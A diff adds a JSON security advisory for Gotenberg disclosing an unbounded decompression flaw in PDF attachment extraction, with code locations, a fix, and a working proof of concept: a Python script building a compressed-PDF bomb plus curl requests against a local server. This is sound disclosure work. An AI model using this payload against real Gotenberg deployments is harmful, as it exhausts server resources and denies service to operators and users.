@@ -1,0 +1,39 @@
+{
+  "modified": "2026-11-22T11:41:14Z",
+  "published": "2026-11-22T11:41:14Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-wgff-j5rr-qrxv",
+  "details": "### Summary\n\nGotenberg's \"extract attachments from PDF\" operation decompresses an embedded file with no size ceiling. For an attachment compressed with a single filter, the `--pdf-max-stream-bytes` safety limit is not applied, so a tiny PDF expands ~1000×: 306 KB into 300 MiB.\r\n\r\nOne small, unauthenticated request makes the server decompress a huge amount, write it to disk, and stream all of it back to the caller. Auth is off by default, so anyone who can reach the API can trigger it. This is resource amplification.\r\n\r\nThe same content compressed with two filters is correctly rejected (HTTP 400), so the limit works everywhere except this single-filter path.\r\n\r\nVersions: affects 9.1.0–9.9.0, including the latest v9.9.0 (released 2026-11-19).\n\n### Details\n\n- **Sink (unbounded copy):** `pkg/modules/pdf/extract.go`, `writeAttachment` (~:163–195). It opens the attachment with `in, err := f.Open(ctx)` (:168) and then `io.Copy(out, in)` (:184) into the request working dir - no `io.LimitReader` / `io.CopyN`, no running total. Called per attachment by `extractAttachmentsOne` (:61–100).\r\n- **Why the limit is skipped:** for an embedded file whose stream has a single `FlateDecode`/`LZWDecode`/`BrotliDecode` filter, litho returns a lazy reader that is outside `MaxStreamBytes`. litho v0.0.16 documents this in `pkg/pdf/limits.go:44–45` (\"An Open function streams a single … filter without holding its output, and that read is not bounded\"); the lazy path is `pkg/internal/filter/decoder.go` `NewStreamReader` (:292–303, \"without the stream budget\"). The multi-filter path is eager and *is* bounded (returns `ErrStreamTooLarge`), which is why a two-filter control is rejected.\r\n- **No other limit covers it:** `--pdf-max-stream-bytes` is wired at `pkg/modules/pdf/pdf.go:53` and passed to litho in `executor.go` (~:216–223), but does not reach this lazy copy. `--pdf-max-embedded-file-bytes` bounds only the embedded PDF that PDF/A validation opens (litho `pkg/pdf/limits.go:74–79`), not attachment extraction. `--api-body-limit` counts request bytes only (`pkg/modules/api/context.go`), not decoded output.\r\n- **Reachability:** `POST /forms/pdf/extract-attachments`, or a `{\"op\":\"extract-attachments\"}` stage on `POST /forms/pdf/pipe` (`pkg/modules/pdf/routes.go:18–60`); unauthenticated by default.\r\n- **Fix:** bound the copy in `writeAttachment`, e.g. `io.Copy(out, io.LimitReader(in, max+1))` (or `io.CopyN`), on overflow delete the partial file and return an input error; reuse the resolved `--pdf-max-stream-bytes`. Optionally also cap the lazy `Open` reader in litho so every caller is bounded by default.\r\n- **Line numbers** verified at v9.8.0 (`d987094`); `extract.go` is byte-identical at v9.9.0, and litho v0.0.16 keeps the unbounded `Open`.\n\n### Proof of concept\n\nReproduced with the official image, rootless Podman, port published only on loopback, synthetic zero-byte input, `curl` from the host. Measured: a 65,867-byte PDF returns a 67,108,864-byte (64 MiB) body despite a 1 MiB limit; the two-filter control is refused.\r\n\r\n1. **Make two PDFs** (single-filter = attack, double-filter = control), each with a 64 MiB zero-byte attachment:\r\n\r\n```bash\r\npython3 - \u003c\u003c'PY'\r\nimport zlib\r\nraw=b\"\\x00\"*(64\u003c\u003c20); once=zlib.compress(raw,9)\r\ndef build(stream,flt,out):\r\n    b=bytearray(); offs=[]\r\n    def o(body): offs.append(len(b)); b.extend((\"%d 0 obj\\n%s\\nendobj\\n\"%(len(offs),body)).encode())\r\n    b.extend(b\"%PDF-1.7\\n\")\r\n    o(\"\u003c\u003c /Type /Catalog /Pages 2 0 R /Names \u003c\u003c /EmbeddedFiles \u003c\u003c /Names [(p.bin) 4 0 R] \u003e\u003e \u003e\u003e \u003e\u003e\")\r\n    o(\"\u003c\u003c /Type /Pages /Kids [3 0 R] /Count 1 \u003e\u003e\")\r\n    o(\"\u003c\u003c /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] \u003e\u003e\")\r\n    o(\"\u003c\u003c /Type /Filespec /F (p.bin) /EF \u003c\u003c /F 5 0 R \u003e\u003e \u003e\u003e\")\r\n    offs.append(len(b)); b.extend((\"5 0 obj\\n\u003c\u003c /Type /EmbeddedFile /Filter %s /Length %d \u003e\u003e\\nstream\\n\"%(flt,len(stream))).encode())\r\n    b.extend(stream); b.extend(b\"\\nendstream\\nendobj\\n\"); x=len(b)\r\n    b.extend((\"xref\\n0 %d\\n0000000000 65535 f \\n\"%(len(offs)+1)).encode())\r\n    for of in offs: b.extend((\"%010d 00000 n \\n\"%of).encode())\r\n    b.extend((\"trailer\\n\u003c\u003c /Size %d /Root 1 0 R \u003e\u003e\\nstartxref\\n%d\\n%%%%EOF\\n\"%(len(offs)+1,x)).encode())\r\n    open(out,\"wb\").write(b)\r\nbuild(once,\"/FlateDecode\",\"single.pdf\")\r\nbuild(zlib.compress(once,9),\"[/FlateDecode /FlateDecode]\",\"double.pdf\")\r\nPY\r\n```\r\n\r\n2. **Start Gotenberg** with a deliberately small decoded-stream limit:\r\n\r\n```bash\r\npodman run -d --rm --name gtbg -p 127.0.0.1:3000:3000 \\\r\n  -e PDF_MAX_STREAM_BYTES=1MB -e API_TIMEOUT=120s \\\r\n  docker.io/gotenberg/gotenberg:9.8.0   # 9.9.0 behaves identically\r\n```\r\n\r\n3. **Attack** - single filter, 64 MiB decoded, limit is 1 MiB:\r\n\r\n```bash\r\ncurl -s -o single.out -w 'HTTP=%{http_code} size=%{size_download}\\n' \\\r\n  -F 'files=@single.pdf' http://127.0.0.1:3000/forms/pdf/extract-attachments\r\n# =\u003e HTTP=200 size=67108864   (64 MiB returned; 1 MiB limit bypassed)\r\n```\r\n\r\n4. **Control** - same content, two filters:\r\n\r\n```bash\r\ncurl -s -o double.out -w 'HTTP=%{http_code} size=%{size_download}\\n' \\\r\n  -F 'files=@double.pdf' http://127.0.0.1:3000/forms/pdf/extract-attachments\r\n# =\u003e HTTP=400   (limit correctly enforced)\r\n```\n\n### Impact\n\nUncontrolled resource consumption / decompression amplification (a \"data amplification\" DoS class; CWE-409, and CWE-400 more broadly). Not memory-unsafe, not RCE, not information disclosure - the amplified data is the attacker's own input echoed back enlarged.\r\n\r\n**Who is impacted:** operators running Gotenberg with the `extract-attachments` stage reachable (its own route, or a `pipe`/conversion stage), which is the default route set. Because authentication is off by default, any client that can reach the API unauthenticated can trigger it; where basic-auth/OIDC is enabled, any authenticated caller can.",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "gotenberg",
+        "purl": "pkg:dhi/gotenberg"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "9.1.0"
+            },
+            {
+              "fixed": "9.9.1"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "go",
+        "source_package": "github.com/gotenberg/gotenberg/v9"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/gotenberg/gotenberg/security/advisories/GHSA-wgff-j5rr-qrxv"
+    }
+  ]
+}
